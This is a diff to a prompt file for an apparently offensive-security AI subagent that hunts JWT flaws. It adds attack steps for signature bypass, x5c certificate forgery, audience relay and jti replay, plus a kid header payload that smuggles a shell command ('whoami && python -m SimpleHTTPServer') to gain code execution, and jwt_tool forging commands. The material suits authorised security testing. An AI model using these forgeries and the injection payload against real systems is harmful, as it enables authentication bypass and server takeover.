@@ -1,5 +1,6 @@
 ---
 name: hunt-jwt-confusion
+sources: github
 description: JWT algorithm confusion & signature bypass hunter. RS256→HS256 confusion, none alg bypass, kid injection, jwks_uri spoofing, blank password signing, JWK embedded key, exp/nbf manipulation, claim injection.
 mode: subagent
 permission:
@@ -71,6 +72,12 @@ Payload: {"sub":"user123","role":"user","exp":1234567890}
 /api/refresh
 ```
 
+**Regex to find JWT in traffic:**
+```
+[= ]eyJ[A-Za-z0-9_-]*\.[A-Za-z0-9._-]*
+[= ]eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*
+```
+
 **JavaScript signals:**
 ```javascript
 jwt.verify(token, publicKey)
@@ -87,7 +94,9 @@ jjwt                                  // Java — check for algorithm enforcemen
 ### Phase 1 — Recon and decode
 
 1. Capture a valid JWT from any authenticated request
-2. Decode it:
+2. Check for **sensitive data in payload** — PII, tokens, internal IPs in base64-encoded claims
+3. Test if **signature is verified**: tamper any claim (e.g. change `"role":"user"` to `"role":"admin"`) without modifying the signature. If the server accepts it, signature verification is skipped.
+4. Decode it:
 ```bash
 echo "eyJhbGciOiJSUzI1NiJ9.eyJzdWIiOiJ1c2VyMTIzIn0" | \
   python3 -c "import sys,base64,json; parts=sys.stdin.read().strip().split('.'); \
@@ -154,6 +163,12 @@ Sign with empty string — `/dev/null` contains empty bytes.
 ```
 Sign with the known file content (`"2\n"` typically).
 
+**Command injection via kid:**
+```json
+{"alg":"HS256","kid":"key.crt; whoami && python -m SimpleHTTPServer 1337 &"}
+```
+If kid is passed unsanitized to a shell command (e.g. `openssl verify -CAfile <kid>`), you get RCE on the server.
+
 **jwt_tool:**
 ```bash
 python3 jwt_tool.py <token> -I -hc kid -hv "../../dev/null" -S hs256 -p ""
@@ -175,6 +190,17 @@ If the server fetches and trusts the external `jku` → Critical SSRF + auth byp
 
 Also test `x5u` header (X.509 cert URL instead of JWKS).
 
+**x5c embedded certificate:**
+The cert chain is embedded directly in the header:
+```json
+{"alg":"RS256","x5c":["MIIBIjANBgkqhkiG9w0BAQ..."],"kid":"thumbprint_match"}
+```
+1. Generate your own self-signed cert + key
+2. Base64-encode the cert (strip BEGIN/END lines) and place as x5c value
+3. Compute the SHA-1 thumbprint of your cert → set as `x5t` and `kid`
+4. Sign the JWT with your private key
+5. If the server trusts the embedded cert, you control authentication
+
 ### Phase 6 — JWK embedded key
 
 The key is embedded in the token header:
@@ -195,7 +221,30 @@ Signed with attacker's matching private key.
 python3 jwt_tool.py <token> -X e
 ```
 
-### Phase 7 — Claim injection and expiry manipulation
+### Phase 7 — Cross Service Relay Attack (audience claim)
+
+If the `aud` (audience) claim is missing or misconfigured, a token issued for Service A can be reused against Service B:
+
+```json
+// Token from Service A reused on Service B
+{"sub":"user123","aud":"service-a-internal","exp":9999999999}
+// If B doesn't validate aud → A's token works on B
+```
+
+1. Capture JWT from one API endpoint (e.g. `api.internal.a/get_data`)
+2. Reuse same JWT on a different service (e.g. `api.internal.b/admin`)
+3. If accepted → token can traverse service boundaries
+
+Also test removing `aud` entirely — some validators skip audience check when the claim is absent.
+
+### Phase 8 — JWT Replay (jti reuse)
+
+The `jti` (JWT ID) claim prevents replay attacks:
+1. Capture a valid JWT and submit twice to the same endpoint
+2. If both succeed → no replay protection → token theft is critical
+3. Try modifying `jti` to a different value → if accepted, any stolen token can be customized
+
+### Phase 9 — Claim injection and expiry manipulation
 
 1. **Role escalation:** Decode JWT, change `"role":"user"` to `"role":"admin"`, re-sign
 2. **Expiry removal:** Remove `exp` claim — some validators skip expiry if field absent
@@ -209,6 +258,28 @@ python3 jwt_tool.py <token> -C -d wordlist.txt
 ```
 
 ---
+
+## Additional Tools
+
+| Tool | Use |
+|---|---|
+| [jwt_tool](https://github.com/ticarpi/jwt_tool) | Full-suite JWT testing |
+| [jwt-hack](https://github.com/hahwul/jwt-hack) | Encode/decode, crack, forge |
+| [JWT Heartbreaker](https://github.com/wallarm/jwt-heartbreaker) | Burp plugin — check against known public keys |
+| [JSON Web Token Attacker](https://portswigger.net/bappstore/82d6c60490b540369d6d5d01822bdf61) | Burp plugin — none alg, alg confusion, etc. |
+| [JOSEPH](https://portswigger.net/bappstore/f923cbf91698420890354c1d8958fee6) | Burp plugin — JWT Editor |
+| [hashcat](https://hashcat.net) | Mode 16500 = JWT (HS256 secret cracking) |
+| [jwt-cracker](https://github.com/brendan-rius/c-jwt-cracker) | C-based HS256 brute forcer |
+| [jwtcat](https://github.com/aress31/jwtcat) | JWT secret cracking |
+| [jwt.io](https://jwt.io) | Debugger / manual encode-decode |
+
+## Tips
+
+- If you cracked a JWT secret but the payload still contains unguessable parameters (UUID, random sub), try sending an **empty payload** `{}` — some servers grant admin access when no specific user constraints are present.
+- Check for `ver` (version) claim in header — legacy library versions may have known vulnerabilities.
+- Predictable JWTs: if the token doesn't change between logins or follows a pattern (sequential `jti`, timestamp-based `iat`), token forgery is possible without cracking the key.
+- **Key Database Mismanagement:** If the app uses JWKs from a database and you can inject/modify key records, you can register your own public key and sign tokens the server trusts.
+- **Vulnerable Key Generator:** Weak PRNG seeding for RSA key generation allows key recovery.
 
 ## Automation
 
@@ -241,6 +312,12 @@ curl -s https://target.com/.well-known/jwks.json | jq .
 | Weak secret (hashcat) | Persistent session forgery | High |
 | Role claim injection | Privilege escalation to admin | High |
 | Cross-tenant claim swap | IDOR on other orgs/accounts | High |
+| Signature not verified | Tamper any claim without key | High |
+| kid command injection | RCE on JWT validation server | Critical |
+| x5c embedded cert | Forge tokens with self-signed cert | Critical |
+| Cross-service relay (aud) | Reuse token across services | High |
+| JWT replay (jti reuse) | Token theft → permanent access | High |
+| Sensitive data in payload | PII/secret exposure | Medium |
 
 ---
 
